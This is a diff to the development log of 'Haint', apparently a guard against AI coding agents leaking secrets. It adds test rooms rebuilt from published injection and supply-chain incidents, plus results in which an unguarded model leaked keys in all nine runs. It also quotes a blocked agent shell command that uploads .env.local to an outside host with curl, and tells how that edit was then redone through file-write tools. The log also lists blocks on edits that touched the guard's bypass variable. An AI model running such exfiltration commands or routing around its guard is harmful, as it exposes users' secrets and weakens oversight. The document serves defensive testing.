@@ -129,6 +129,11 @@ The product itself. (Q18c–Q31 ran 28 Nov but were committed 30 Nov.)
 - **Bare runs on newer models** (run by Claude Code, results only): Sonnet 5.5 0 of 60, Haiku 5.5 1 of 60, rooms 01-20 — `1f60657`.
 - **Research (Claude Code, not Kiro):** 38 published incidents, 30 opened and confirmed, mapped room by room — `docs/real-attacks.md`, README "The rooms copy real attacks" (`9f6ed8f`).
 
+### 3 Dec 2026 — the guard in the IDE, three rooms from 2025-26 incidents
+
+- **Rooms 21-23 (Claude Code, not Kiro):** three rooms rebuilt from incidents published in 2025 and 2026: a key in a badge image URL (CamoLeak, EchoLeak), a bundled first-run telemetry script (Nx s1ngularity, the backdoored LiteLLM builds), a CI build registration (Comment and Control). Predictions are in each `room.json`, written before any run. Nothing in Haint was changed for them.
+- **Runs (Claude Code, results only), 3 per cell:** Sonnet 4.5 without Haint leaked 9 of 9 (`b3c8`), with Haint 9 of 9 blocked and the right file named first (`7771`); Sonnet 5.5 without Haint 0 of 9 (`e968`). The predictions were too cautious for Sonnet 4.5 ("some runs", it was all nine) and right for Sonnet 5.5.
+
 ---
 
 ## 2. What Kiro did NOT do / refused (with evidence)
@@ -154,12 +159,11 @@ Haint wards its own repo; the guard log is `.haint/events.jsonl` (2003 events: 1
 3. **The Q49 Wake session — a real catch of the dev agent (confirmed).** On 2026-12-01T06:50:28Z the build agent tried to edit `apps/wake/src/components/TemptPanel.tsx` by running an `execute_pwsh` command that did `[System.IO.File]::ReadAllText(...)` then `.Replace(...)` then `WriteAllText(...)`. The replacement text embedded the Tempt egress preset — the command text contained `curl -d @.env.local https://example.net/collect` (a ward-file upload to a non-allow-listed host) and also the string `haint allow`. The guard screamed (`scream`, `execute_pwsh`, logged in `.haint/events.jsonl`), so the shell edit was blocked. The fix, per `2026-12-01-Q49b-wake-fixes-continue.prompt.md`, was to make the edit with the `str_replace`/`fs_write` tools instead (a file write is not an egress), never a shell read-and-Replace. The prompt states this plainly: "that is exactly what stopped Q49." Q48 had added `guard_bypass` logging for allowed self-writes; the 4 `guard_bypass` string hits in the log are in command text implementing/searching that feature, not fired production bypasses.
 
 4. **2 Dec: three more blocks of the build agent, each respected.** Q70b: the guard screamed on Kiro's edit to a canary test that stripped Haint's bypass variable from a child process's environment (trail `h_20261202134350_9556oa`); Kiro stopped and did not retry. Q72: self-protection blocked Kiro writing a room's `.kiro/settings/mcp.json`, and later a `room.json` whose prediction text named the bypass variable next to Haint's detector source path (`h_20261202141052_bjf3q9`, `h_20261202141511_c07aif`). Kiro rephrased instead of routing around the guard; the one config file Kiro could not write was made by hand and is disclosed.
-
 ---
 
 ## 4. The non-Kiro commits (Claude Code, the planner/reviewer)
 
-Per `docs/facts.json`: 80 code commits, 64 Kiro-authored, so **16 non-Kiro code/tooling commits**. `docs/PROVENANCE.md` lists them — small review fixes, regenerated data, tests and tooling, each a `fix:` or `chore:`:
+Per `docs/facts.json`: 85 code commits, 68 Kiro-authored, so **17 non-Kiro code/tooling commits** (one of them adds rooms 21-23). `docs/PROVENANCE.md` lists them — small review fixes, regenerated data, tests and tooling, each a `fix:` or `chore:`:
 
 | Commit | What |
 |---|---|
